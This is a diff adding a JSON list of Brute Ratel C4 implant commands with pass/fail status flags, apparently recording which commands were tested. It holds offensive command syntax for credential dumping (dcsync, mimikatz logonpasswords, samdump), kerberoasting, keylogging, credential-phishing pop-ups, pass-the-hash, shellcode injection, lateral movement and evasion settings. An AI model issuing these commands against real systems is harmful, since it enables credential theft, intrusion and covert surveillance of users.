@@ -1,0 +1,630 @@
+[
+ {
+  "cmd": "acl C:\\Program Files\\PIM Solution\\bin path",
+  "status": true
+ },
+ {
+  "cmd": "addpriv SeLoadDriverPrivilege, addpriv SeDebugPrivilege",
+  "status": true
+ },
+ {
+  "cmd": "applist",
+  "status": true
+ },
+ {
+  "cmd": "arp",
+  "status": true
+ },
+ {
+  "cmd": "cd C:\\<directory>",
+  "status": true
+ },
+ {
+  "cmd": "clear parent",
+  "status": true
+ },
+ {
+  "cmd": "clear cfg",
+  "status": true
+ },
+ {
+  "cmd": "clear child",
+  "status": true
+ },
+ {
+  "cmd": "clear coffargs",
+  "status": true
+ },
+ {
+  "cmd": "clear dllblock",
+  "status": true
+ },
+ {
+  "cmd": "clear module_stomp",
+  "status": true
+ },
+ {
+  "cmd": "clear parent",
+  "status": true
+ },
+ {
+  "cmd": "clear psimport",
+  "status": true
+ },
+ {
+  "cmd": "clear spoof_args",
+  "status": true
+ },
+ {
+  "cmd": "vault",
+  "status": true
+ },
+ {
+  "cmd": "clear winrm_config",
+  "status": true
+ },
+ {
+  "cmd": "clear wmiconfig",
+  "status": true
+ },
+ {
+  "cmd": "cls",
+  "status": true
+ },
+ {
+  "cmd": "coffexec /home/paranoidninja/someobjectfile.o <args>",
+  "status": true
+ },
+ {
+  "cmd": "cp C:\\\\badger.exe C:\\\\windows\\\\system32\\\\badger.exe",
+  "status": true
+ },
+ {
+  "cmd": "crisis_monitor",
+  "status": true
+ },
+ {
+  "cmd": "curl ssl xyz.azureedge.net, curl ssl xyz.azureedge.net/tabs/features/, curl no-ssl 192.168.1.100:8443/tabs/features/",
+  "status": true
+ },
+ {
+  "cmd": "dcenum",
+  "status": true
+ },
+ {
+  "cmd": "dcsync, dcsync administrator, dcsync administrator darkvortex.corp",
+  "status": true
+ },
+ {
+  "cmd": "disable_hwbp",
+  "status": true
+ },
+ {
+  "cmd": "dns_interval 500",
+  "status": true
+ },
+ {
+  "cmd": "dnscache",
+  "status": true
+ },
+ {
+  "cmd": "download C:\\\\Windows\\\\System32\\\\drivers\\\\etc\\\\hosts 4096 (sends 4MB every request)",
+  "status": false
+ },
+ {
+  "cmd": "drivers",
+  "status": true
+ },
+ {
+  "cmd": "dumpclip",
+  "status": true
+ },
+ {
+  "cmd": "exit_process",
+  "status": true
+ },
+ {
+  "cmd": "exit_thread",
+  "status": true
+ },
+ {
+  "cmd": "fileinfo <filename>",
+  "status": true
+ },
+ {
+  "cmd": "get downloads",
+  "status": true
+ },
+ {
+  "cmd": "get child",
+  "status": true
+ },
+ {
+  "cmd": "get downloads",
+  "status": true
+ },
+ {
+  "cmd": "get env",
+  "status": true
+ },
+ {
+  "cmd": "get killdate",
+  "status": true
+ },
+ {
+  "cmd": "get malloc",
+  "status": true
+ },
+ {
+  "cmd": "get module_stomp",
+  "status": true
+ },
+ {
+  "cmd": "get obfsleep",
+  "status": true
+ },
+ {
+  "cmd": "get parent",
+  "status": true
+ },
+ {
+  "cmd": "get rop",
+  "status": true
+ },
+ {
+  "cmd": "get sentinel_sleep",
+  "status": true
+ },
+ {
+  "cmd": "get spoof_args",
+  "status": true
+ },
+ {
+  "cmd": "get start_address",
+  "status": true
+ },
+ {
+  "cmd": "get tasks",
+  "status": true
+ },
+ {
+  "cmd": "get tcppivot",
+  "status": true
+ },
+ {
+  "cmd": "get threadex",
+  "status": true
+ },
+ {
+  "cmd": "get token_vault",
+  "status": true
+ },
+ {
+  "cmd": "get winrm_config",
+  "status": true
+ },
+ {
+  "cmd": "get wmiconfig",
+  "status": true
+ },
+ {
+  "cmd": "get_system",
+  "status": true
+ },
+ {
+  "cmd": "grab_token <pid>",
+  "status": true
+ },
+ {
+  "cmd": "help, help <command>",
+  "status": true
+ },
+ {
+  "cmd": "icmp_ping 192.168.0.1",
+  "status": true
+ },
+ {
+  "cmd": "idletime",
+  "status": true
+ },
+ {
+  "cmd": "impersonate DC01\\paranoidninja, impersonate 1",
+  "status": true
+ },
+ {
+  "cmd": "ipstats",
+  "status": true
+ },
+ {
+  "cmd": "kerberoast mssqlsvc/vortexdc",
+  "status": true
+ },
+ {
+  "cmd": "keylogger",
+  "status": true
+ },
+ {
+  "cmd": "kill 1234",
+  "status": true
+ },
+ {
+  "cmd": "list_modules <pid>",
+  "status": true
+ },
+ {
+  "cmd": "loadr /home/paranoidninja/some.dll someargs",
+  "status": true
+ },
+ {
+  "cmd": "local_sessions",
+  "status": true
+ },
+ {
+  "cmd": "lockws",
+  "status": true
+ },
+ {
+  "cmd": "lookup google.com, lookup DC01",
+  "status": true
+ },
+ {
+  "cmd": "ls, ls C:\\bruteratel\\, ls \\\\DC01\\C$\\",
+  "status": true
+ },
+ {
+  "cmd": "lsdr",
+  "status": true
+ },
+ {
+  "cmd": "make_token <local/network> <domain/host> <username> <password>, make_token network bruteratel.corp administrator admin@123",
+  "status": true
+ },
+ {
+  "cmd": "memdump <pid>",
+  "status": true
+ },
+ {
+  "cmd": "memexec /home/paranoidninja/Documents/mimikatz.exe \"coffee\" \"exit\"",
+  "status": true
+ },
+ {
+  "cmd": "memhook 7FFA82098440 4831C0C3 (performs [xor rax, rax; ret;] on 0x7FFA82098440)",
+  "status": true
+ },
+ {
+  "cmd": "mimikatz privilege::debug, mimikatz \"privilege::debug\" \"sekurlsa::logonpasswords\"",
+  "status": true
+ },
+ {
+  "cmd": "mkdir C:\\bruteratel",
+  "status": true
+ },
+ {
+  "cmd": "mv C:\\\\badger.exe C:\\\\windows\\\\system32\\\\badger.exe",
+  "status": true
+ },
+ {
+  "cmd": "- net users\n\t\t\t- net users DC01\n\t\t\t- net user paranoidninja\n\t\t\t- net user DC01 paranoidninja\n\t\t\t- net user bruteratel.corp paranoidninja,\n\t\t\t- net groups\n\t\t\t- net groups DC01\n\t\t\t- net group Administrators\n\t\t\t- net group DC01 Domain Admins\n\t\t\t- net group bruteratel.corp Domain Admins",
+  "status": true
+ },
+ {
+  "cmd": "net_use add <local drive> <remote path> <username> <password>, net_use add D: \\\\live.sysinternals.com\\tools, net_use del D:",
+  "status": true
+ },
+ {
+  "cmd": "netshares, netshares DC01, netshares DC01 privs",
+  "status": true
+ },
+ {
+  "cmd": "netstat",
+  "status": true
+ },
+ {
+  "cmd": "passpol, passpol DC01",
+  "status": true
+ },
+ {
+  "cmd": "phantom_thread <pid> <tid> <rdll/shc> <local path of shellcode/rdll>",
+  "status": true
+ },
+ {
+  "cmd": "phish_creds <pop up box title>, phish_creds \"Microsoft Outlook\"",
+  "status": true
+ },
+ {
+  "cmd": "pivot_smb \\\\.\\pipe\\mynamedpipe",
+  "status": true
+ },
+ {
+  "cmd": "pivot_tcp test 10000",
+  "status": true
+ },
+ {
+  "cmd": "pivot_winrm ipconfig.exe",
+  "status": true
+ },
+ {
+  "cmd": "portscan 192.168.0.1 80 443 3389 1024-5000",
+  "status": true
+ },
+ {
+  "cmd": "preview passwords.txt, preview C:\\Windows\\system32\\Drivers\\etc\\hosts",
+  "status": true
+ },
+ {
+  "cmd": "ps",
+  "status": true
+ },
+ {
+  "cmd": "ps_ex DC01",
+  "status": true
+ },
+ {
+  "cmd": "psexec DC01 <payload profile>, psexec DC01 no-profile",
+  "status": false
+ },
+ {
+  "cmd": "psgrep explorer",
+  "status": true
+ },
+ {
+  "cmd": "psimport /home/paranoidninja/PowerView.ps1",
+  "status": true
+ },
+ {
+  "cmd": "psreflect echo $psversiontable",
+  "status": true
+ },
+ {
+  "cmd": "pth <spawn/imp> <domain/host> <username> <ntlm hash> <process> <cmdline args>",
+  "status": true
+ },
+ {
+  "cmd": "pwd",
+  "status": true
+ },
+ {
+  "cmd": "query_session DC01",
+  "status": true
+ },
+ {
+  "cmd": "record_screen <quality> <minutes>, eg.: record_screen low 10",
+  "status": false
+ },
+ {
+  "cmd": "reg hklm SYSTEM\\CurrentControlSet\\Services",
+  "status": true
+ },
+ {
+  "cmd": "revtoken",
+  "status": true
+ },
+ {
+  "cmd": "rm C:\\badger.exe",
+  "status": true
+ },
+ {
+  "cmd": "rmdir C:\\bruteratel",
+  "status": true
+ },
+ {
+  "cmd": "routes",
+  "status": true
+ },
+ {
+  "cmd": "rportfwd <bind host> <bind port> <forward host> <forward port>, rportfwd 0.0.0.0 8080 172.16.219.1 9090",
+  "status": true
+ },
+ {
+  "cmd": "run whoami.exe, run ipconfig.exe /all",
+  "status": true
+ },
+ {
+  "cmd": "runas <domain/host> <username> <password> <process path> <process arguments>, runas bruteratel.corp administrator admin@123 C:\\badger.exe",
+  "status": true
+ },
+ {
+  "cmd": "samdump",
+  "status": true
+ },
+ {
+  "cmd": "sccreate <localhost/target host> <service name> <target service file path>, sccreate DC01 TransactionBrokerService C:\\Windows\\TransactionBrokerService.exe",
+  "status": true
+ },
+ {
+  "cmd": "scdelete <localhost/target host> <service name>, scdelete DC01 TransactionBrokerService",
+  "status": true
+ },
+ {
+  "cmd": "scdivert <localhost/target host> <service name> <service file path>, scdivert DC01 iphelper C:\\Windows\\TransactionBrokerService.exe",
+  "status": true
+ },
+ {
+  "cmd": "schtquery, schtquery DC01 full/basic, schtquery DC01 basic/full XblGameSaveTask",
+  "status": true
+ },
+ {
+  "cmd": "scquery, scquery DC01 full/basic, scquery DC01 full/basic w32time",
+  "status": true
+ },
+ {
+  "cmd": "screenshot",
+  "status": true
+ },
+ {
+  "cmd": "scstart <localhost/target host> <service name>, scstart DC01 TransactionBrokerService",
+  "status": true
+ },
+ {
+  "cmd": "scstop <localhost/target host> <service name>, scstop DC01 TransactionBrokerService",
+  "status": true
+ },
+ {
+  "cmd": "sentinel forest (&(objectClass=user)(objectCategory=person)), sentinel darkvortex.corp \"(objectClass=user)\" distinguishedName cn name lastLogon. For spaced attributes: sentinel domain \"(&(objectClass=*)(memberOf=CN=Cert Publishers,CN=Users,DC=ecorp,DC=local))\"",
+  "status": true
+ },
+ {
+  "cmd": "set dllblock, set child werfault.exe",
+  "status": false
+ },
+ {
+  "cmd": "set cfg",
+  "status": true
+ },
+ {
+  "cmd": "set child C:\\Windows\\System32\\werfault.exe, set child C:\\Windows\\System32\\svchost.exe -k LocalService -p",
+  "status": true
+ },
+ {
+  "cmd": "set dllblock",
+  "status": true
+ },
+ {
+  "cmd": "set env myUserDesktop C:\\Users\\vendetta\\Desktop",
+  "status": true
+ },
+ {
+  "cmd": "set killdate 18 Sep 21 12:45 CST",
+  "status": true
+ },
+ {
+  "cmd": "set malloc 0, set malloc 1",
+  "status": false
+ },
+ {
+  "cmd": "set module_stomp netshell.dll",
+  "status": true
+ },
+ {
+  "cmd": "set obfsleep",
+  "status": false
+ },
+ {
+  "cmd": "set parent 1234",
+  "status": true
+ },
+ {
+  "cmd": "set rop jmp ntdll, set rop call kernel32",
+  "status": false
+ },
+ {
+  "cmd": "set sentinel_sleep 60 40, sleep 0",
+  "status": true
+ },
+ {
+  "cmd": "set spoof_args powershell.exe echo $psversiontable",
+  "status": true
+ },
+ {
+  "cmd": "set start_address ntdll!RtlAllocateHeap",
+  "status": true
+ },
+ {
+  "cmd": "set threadex 1, set threadex 2",
+  "status": false
+ },
+ {
+  "cmd": "set winrm_config <remote host> <domain\\username> <password>, set winrm_config vortexdc.darkvortex.corp darkvortex.corp\\administrator admin@123",
+  "status": true
+ },
+ {
+  "cmd": "set wmiconfig ROOT\\CIMV2 <domain> <username> <password>, set wmiconfig \\\\hostname\\ROOT\\CIMV2 <domain> <username> <password>",
+  "status": true
+ },
+ {
+  "cmd": "set_coffargs <filepath1> <filepath2> <filepath3>",
+  "status": "PANIC"
+ },
+ {
+  "cmd": "shadowcloak",
+  "status": true
+ },
+ {
+  "cmd": "sharescan /home/paranoidninja/seatbelt/hostnames.txt",
+  "status": false
+ },
+ {
+  "cmd": "sharpinline /home/paranoidninja/seatbelt.exe all",
+  "status": true
+ },
+ {
+  "cmd": "sharpreflect /home/paranoidninja/seatbelt.exe all",
+  "status": true
+ },
+ {
+  "cmd": "shellspawn <open/runas> <process path> <process arguments>, shellspawn runas C:\\badger.exe ('runas' argument will popup a UAC to the user)",
+  "status": true
+ },
+ {
+  "cmd": "shinject_ex <pid> /home/paranoidninja/badger.bin",
+  "status": false
+ },
+ {
+  "cmd": "sleep 60 40, sleep 0",
+  "status": true
+ },
+ {
+  "cmd": "socks 4a 9050, socks 5 9050, socks 5 127.0.0.1:9050, socks 5 9050 <username> <password>",
+  "status": false
+ },
+ {
+  "cmd": "socks_stop",
+  "status": true
+ },
+ {
+  "cmd": "stop_task 1",
+  "status": true
+ },
+ {
+  "cmd": "suspended_run C:\\windows\\system32\\notepad.exe <commandline args>",
+  "status": true
+ },
+ {
+  "cmd": "switch_profile <payload profile>",
+  "status": false
+ },
+ {
+  "cmd": "sysinfo",
+  "status": true
+ },
+ {
+  "cmd": "system_exec C:\\badger.exe, system_exec C:\\whoami.exe /priv",
+  "status": true
+ },
+ {
+  "cmd": "threads <pid>, threads <pid> alertable, threads all, threads all alertable",
+  "status": true
+ },
+ {
+  "cmd": "timeloop 5 10 'local_sessions' (will run the 'local_sessions' command every 10 seconds upto 5 times)",
+  "status": true
+ },
+ {
+  "cmd": "upload /home/paranoidninja/badger.exe",
+  "status": true
+ },
+ {
+  "cmd": "uptime",
+  "status": true
+ },
+ {
+  "cmd": "userinfo",
+  "status": true
+ },
+ {
+  "cmd": "vault_remove DC01\\paranoidninja>",
+  "status": true
+ },
+ {
+  "cmd": "windowlist",
+  "status": true
+ },
+ {
+  "cmd": "wmiexec C:\\badger.exe",
+  "status": true
+ },
+ {
+  "cmd": "wmiquery SELECT * FROM Win32_OperatingSystem",
+  "status": true
+ }
+]
